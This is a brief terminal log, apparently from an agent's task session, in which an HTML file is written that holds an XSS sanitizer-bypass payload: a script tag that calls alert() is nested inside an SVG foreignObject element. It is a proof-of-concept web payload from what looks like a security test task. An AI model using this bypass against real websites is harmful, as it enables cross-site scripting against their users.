@@ -1,0 +1,21 @@
+New Terminal Output:
+
+root@bd9f6b5d4ed8:/app# cat > /app/out.html << 'EOF'
+> <!DOCTYPE html>
+> <html>
+> <head>
+>     <title>XSS Bypass Test</title>
+> </head>
+> <body>
+>     <h1>Testing XSS Bypass</h1>
+>     <svg>
+>         <foreignObject width="100" height="50">
+>             <body xmlns="http://www.w3.org/1999/xhtml">
+>                 <script>alert('XSS Bypass Successful!')</script>
+>             </body>
+>         </foreignObject>
+>     </svg>
+> </body>
+> </html>
+> EOF
+root@bd9f6b5d4ed8:/app#
